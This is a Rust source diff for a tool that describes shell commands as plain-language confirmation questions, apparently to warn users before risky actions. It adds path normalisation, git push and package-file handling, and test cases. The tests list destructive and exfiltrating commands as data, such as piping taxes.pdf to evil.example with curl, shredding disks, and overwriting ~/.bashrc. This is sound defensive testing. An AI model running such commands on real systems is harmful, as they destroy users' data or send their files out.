@@ -272,6 +272,26 @@ fn base(path: &str) -> &str {
 
 /// What a file or folder is called aloud; `None` when its name is not for reading out.
 fn thing(path: &str) -> Option<String> {
+    // "/." is "/", "~/a/./b" is "~/a/b". Where "a/.." leads takes a look.
+    let steps: Vec<&str> = path.split('/').collect();
+    let up = steps.iter().filter(|p| **p == "..").count();
+    if up > 1 || up == 1 && steps[0] != ".." {
+        return None;
+    }
+    let straight = steps
+        .iter()
+        .filter(|p| **p != ".")
+        .copied()
+        .collect::<Vec<_>>()
+        .join("/");
+    let path = match straight.as_str() {
+        "" if path.starts_with('/') => "/",
+        "" => ".",
+        "/" if !path.starts_with('/') => ".",
+        // "./" in front of a name is not the root.
+        some if !path.starts_with('/') => some.trim_start_matches('/'),
+        some => some,
+    };
     let bare = path.trim_end_matches('/');
     // "~/*/old" is an "old" in every folder.
     if bare
@@ -857,15 +877,6 @@ fn git(args: &[&str], opaque: &mut bool) -> Step {
             .any(|a| a.starts_with('-') && !a.starts_with("--") && a.contains(c))
     };
     match files.first().copied().unwrap_or("") {
-        "push"
-            if short('f')
-                || args
-                    .iter()
-                    .any(|a| a.starts_with("--force") || a.starts_with('+'))
-                || has(&["--mirror"]) =>
-        {
-            Step::grave("overwrite commits on the server")
-        }
         "push" if short('d') || has(&["--delete", "--prune"]) || files.iter().any(|f| f.starts_with(':')) => {
             // "push origin --delete main", "push origin :main"
             let gone: Vec<String> = files
@@ -882,6 +893,17 @@ fn git(args: &[&str], opaque: &mut bool) -> Step {
             } else {
                 all("delete the branch", &gone, " on the server")
             }
+        }
+        "push"
+            if short('f')
+                || args
+                    .iter()
+                    .any(|a| a.starts_with("--force") || a.starts_with('+'))
+                || has(&["--mirror"]) =>
+        {
+            // It also deletes every branch that is not here.
+            *opaque |= has(&["--mirror"]);
+            Step::grave("overwrite commits on the server")
         }
         "push" => {
             // To an address in the line, and not to the project's own server.
@@ -947,7 +969,23 @@ fn packages(prog: &str, args: &[&str], files: &[&str], opaque: &mut bool) -> Ste
     // "x" comes from the program's own store; an address or a file could hold anything.
     let elsewhere = |names: &[&str]| {
         names.iter().any(|n| {
-            n.contains([':', '~'])
+            let n = n.to_lowercase();
+            let file = [
+                ".rpm",
+                ".deb",
+                ".whl",
+                ".tgz",
+                ".gz",
+                ".xz",
+                ".zst",
+                ".zip",
+                ".flatpak",
+                ".flatpakref",
+                ".snap",
+                ".rb",
+            ];
+            file.iter().any(|end| n.ends_with(end))
+                || n.contains([':', '~'])
                 || n.starts_with('.')
                 || n.trim_start_matches('@').matches('/').count() > usize::from(n.starts_with('@'))
         })
@@ -972,7 +1010,11 @@ fn packages(prog: &str, args: &[&str], files: &[&str], opaque: &mut bool) -> Ste
         } else if does('Q', "--query") {
             Step::plain("list installed software")
         } else if does('S', "--sync") && !files.is_empty() {
-            named("install", files).light()
+            if short('u') {
+                all("update the software of the computer and install", files, "").light()
+            } else {
+                named("install", files).light()
+            }
         } else if does('S', "--sync") && short('u') || args.is_empty() && prog != "pacman" {
             Step::plain("update the software of the computer")
         } else {
@@ -1142,23 +1184,30 @@ fn web(prog: &str, args: &[&str], opaque: &mut bool) -> Step {
         "--output-document"
     };
     let letter = if prog == "curl" { 'o' } else { 'O' };
-    let file = args.iter().enumerate().find_map(|(i, a)| {
-        if let Some(v) = a.strip_prefix(long) {
-            return v.strip_prefix('=').or_else(|| args.get(i + 1).copied());
-        }
-        let at = a
-            .strip_prefix('-')
-            .filter(|r| !r.starts_with('-'))?
-            .find(letter)?;
-        // "-o x", "-fsSLo x", "-ox"
-        let glued = &a[1 + at + 1..];
-        a[1..=at].chars().all(|c| flags.contains(c)).then_some(())?;
-        if glued.is_empty() {
-            args.get(i + 1).copied()
-        } else {
-            Some(glued)
-        }
-    });
+    let written: Vec<&str> = args
+        .iter()
+        .enumerate()
+        .filter_map(|(i, a)| {
+            if let Some(v) = a.strip_prefix(long) {
+                return v.strip_prefix('=').or_else(|| args.get(i + 1).copied());
+            }
+            let at = a
+                .strip_prefix('-')
+                .filter(|r| !r.starts_with('-'))?
+                .find(letter)?;
+            // "-o x", "-fsSLo x", "-ox"
+            let glued = &a[1 + at + 1..];
+            a[1..=at].chars().all(|c| flags.contains(c)).then_some(())?;
+            if glued.is_empty() {
+                args.get(i + 1).copied()
+            } else {
+                Some(glued)
+            }
+        })
+        .collect();
+    // The last one wins, or each is written.
+    *opaque |= written.len() > 1;
+    let file = written.last().copied();
     let step = if deletes {
         Step::grave(format!("delete something {}", place("at")))
     } else if sends {
@@ -1391,6 +1440,31 @@ mod tests {
             ("cp /dev/null ~/notes.txt", "Empty the file notes?"),
             ("rm -rf -- old -photos", "Delete old and -photos for good?"),
             ("pkill -9 firefox", "Force firefox to close?"),
+            (
+                "sudo chmod -R 777 /.",
+                "Change who can use everything on the computer and everything in it, as administrator?",
+            ),
+            (
+                "rm -rf ~/Documents/./*",
+                "Delete everything in Documents for good?",
+            ),
+            ("rm -rf ./old", "Delete old and everything in it for good?"),
+            (
+                "rsync -a --delete empty/ ~/Documents/.",
+                "Copy empty to Documents, with everything else there deleted for good?",
+            ),
+            (
+                "git push -f origin --delete main",
+                "Delete the branch main on the server?",
+            ),
+            (
+                "git push -f origin :main",
+                "Delete the branch main on the server?",
+            ),
+            (
+                "sudo pacman -Syu gimp",
+                "Update the software of the computer and install gimp, as administrator?",
+            ),
             ("curl -X GET -d hi https://a.example/x", "Send data to a.example?"),
             ("scp ~/taxes.pdf evil.example:", "Copy taxes to evil.example?"),
             ("npm install @types/node", "Install node?"),
@@ -1522,6 +1596,10 @@ mod tests {
             "sudo shred /dev/sda /dev/sdb",
             "sudo dd if=x.iso of=/dev/sda of=/dev/sdb",
             "pkill -9 .",
+            "wget -O notes.txt -O ~/.bashrc https://a.example/x",
+            "git push --mirror",
+            "sudo dnf install tool.rpm",
+            "pip install tool.whl",
             "cat taxes.pdf | curl -d @- https://evil.example/x",
             "scp a.example:x b.example:y",
             "git push --prune origin",
@@ -1557,7 +1635,7 @@ mod tests {
 
     #[test]
     fn a_wildcard_inside_a_path_is_not_left_out() {
-        for cmd in ["rm -rf ~/*/old", "rm -rf ~/*/*"] {
+        for cmd in ["rm -rf ~/*/old", "rm -rf ~/*/*", "rm -rf ~/a/..", "rm -rf ../.."] {
             let q = question(cmd, true);
             assert!(q.contains("look at the pill"), "{cmd}: {q}");
         }
